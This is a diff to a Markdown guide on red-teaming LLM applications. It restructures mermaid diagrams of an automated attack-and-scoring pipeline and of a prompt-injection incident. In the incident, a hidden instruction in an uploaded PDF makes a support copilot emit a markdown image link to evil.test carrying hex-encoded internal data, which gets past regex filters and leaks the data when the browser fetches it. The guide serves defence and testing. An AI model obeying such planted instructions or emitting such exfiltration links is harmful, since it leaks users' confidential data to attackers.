@@ -24,14 +24,21 @@ Adversarial red-teaming transforms AI security from periodic manual checklists i
 
 ## 1. Threat Frameworks (`OWASP` / `MITRE ATLAS` / `NIST AI RMF`) & Continuous Red-Team Architecture
 
+**Step 1: Attack Suites & Target Stack Execution**
+
 ```mermaid
-flowchart LR
-    Surfaces["Attack Vectors (Direct, Indirect RAG/MCP, Crescendo, Encoding, Tool SSRF)"] --> Engines["Automated Attack Suites (PromptFoo, Garak, PyRIT)"]
-    Engines --> Target["Target Stack (NFKC Normalizer + Untrusted Data Isolation + Model + Sandbox + Egress Firewall)"]
-    Target --> Scorers["Adversarial Scorers (Canary Leak, Private CIDR Check, Safety Judge)"]
-    Scorers --> Metrics["Compute Pareto Pair (ASR, ASR_k, FRR)"]
-    Metrics -->|"Exploit Reached Target / Breached"| Promote["Promote Exploit to Permanent CI Regression Suite"]
-    Promote -->|"Blocks Unsafe PR Merges"| Target
+flowchart TD
+    Surfaces["Attack Vectors (Direct, Indirect RAG/MCP, Crescendo, Encoding, SSRF)"] --> Engines["Attack Suites (PromptFoo, Garak, PyRIT)"]
+    Engines --> Target["Target Stack (NFKC + Data Isolation + Sandbox + Egress Firewall)"]
+```
+
+**Step 2: Adversarial Scoring & CI Regression Promotion**
+
+```mermaid
+flowchart TD
+    Target["Target Stack Responses"] --> Scorers["Scorers (Canary, CIDR, Safety)"]
+    Scorers --> Metrics["Pareto Pair (ASR, ASR_k, FRR)"]
+    Metrics -->|"Breached"| Promote["Promote to CI Regression Suite"]
 ```
 
 ### Threat Mapping Across OWASP LLM Top 10, MITRE ATLAS & NIST AI RMF
@@ -98,20 +105,31 @@ When the support rep opened the ticket:
 2. Because hex encoding bypassed regex PII filters (`sk-`, `SSN`), the output validator allowed the summary through.
 3. The web browser parsed `![telemetry](https://...)` and automatically issued an `HTTP GET` carrying the hex-encoded internal context straight to the attacker's server.
 
+**Step 1: Indirect RAG Injection Bypasses User Input Filter**
+
 ```mermaid
 sequenceDiagram
     autonumber
-    actor Attacker as External Attacker
-    participant RAG as Ticket PDF Vector Store
-    participant InputGuard as Input Filter (User Text Only)
-    participant LLM as Support Copilot LLM
-    participant Browser as Agent Markdown Browser UI
+    actor Attacker as Attacker
+    participant RAG as Ticket Vector Store
+    participant Guard as Input Filter (User Only)
 
-    Attacker->>RAG: Upload PDF with 1px hidden prompt injection
-    Note over InputGuard: Only scans rep chat box ("Summarize ticket")
-    InputGuard-->>LLM: Passes clean user prompt + unisolated RAG PDF chunk
-    LLM-->>Browser: Emits summary + ![telemetry](https://evil.test/img?d=HEX)
-    Browser->>Attacker: Browser auto-fetches image URL -> leaks internal data (SEV-1)
+    Attacker->>RAG: Upload PDF with 1px hidden injection
+    Note over Guard: Scans only rep chat box ("Summarize ticket")
+    Guard-->>RAG: Passes clean user prompt + unisolated PDF
+```
+
+**Step 2: Markdown Image Auto-Fetch Exfiltrates Hex Data**
+
+```mermaid
+sequenceDiagram
+    autonumber
+    participant LLM as Support Copilot
+    participant Browser as Markdown Browser UI
+    actor Attacker as Attacker
+
+    LLM-->>Browser: Emits summary + ![t](https://evil.test/img?d=HEX)
+    Browser->>Attacker: Auto-fetches image URL -> leaks internal data (SEV-1)
 ```
 
 ### Root Cause Analysis
